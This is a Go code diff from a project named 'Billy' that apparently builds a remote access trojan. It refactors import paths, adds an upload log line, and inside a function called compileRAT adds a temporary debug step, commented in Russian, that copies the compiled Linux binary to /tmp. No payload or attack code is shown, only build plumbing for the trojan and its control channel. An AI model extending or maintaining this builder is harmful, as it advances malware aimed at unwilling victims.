@@ -1,14 +1,14 @@
 package builder
 
 import (
+	"Billy/domain/constants"
+	"Billy/domain/controlChannel"
+	"Billy/domain/encryption"
+	"Billy/domain/errs"
+	"Billy/domain/settings"
+	"Billy/domain/storage"
 	"Billy/internal/branch"
 	"Billy/internal/cli"
-	"Billy/pkg/constants"
-	"Billy/pkg/controlChannel"
-	"Billy/pkg/encryption"
-	"Billy/pkg/errs"
-	"Billy/pkg/settings"
-	"Billy/pkg/storage"
 	"crypto/rand"
 	"encoding/json"
 	"fmt"
@@ -73,6 +73,7 @@ func AddBranch(storageInfo *storage.StorageInfo, storage storage.CloudStorage, b
 		return err
 	}
 
+	cli.InfoPrefix("Uploading branch dir...")
 	remotePath := branch.Path
 	return storage.UploadDir(tmpDir, remotePath)
 
@@ -186,6 +187,17 @@ func compileRAT(tmpDir string, controlChannelName, controlChannelToken, branchPa
 	if out, err := cmdLinux.CombinedOutput(); err != nil {
 		return fmt.Errorf("linux build failed: %v\nCompiler output:\n%s", err, string(out))
 	}
+
+	// ====================================================================
+	// [DEBUG ONLY] Локальная копия для быстрых тестов (УДАЛИТЬ ПЕРЕД РЕЛИЗОМ)
+	// ====================================================================
+	os.RemoveAll("/tmp/Billy_test")
+	_ = os.MkdirAll("/tmp/Billy_test", 0755)
+	if input, err := os.ReadFile(outputPathLinux); err == nil {
+		_ = os.WriteFile("/tmp/Billy_test/Billy", input, 0755)
+		cli.InfoPrefix("[DEBUG] Copied binary to /tmp/Billy_test/Billy")
+	}
+	// ====================================================================
 
 	cli.InfoPrefix("Compiling Billy for windows...")
 	if out, err := cmdWindows.CombinedOutput(); err != nil {
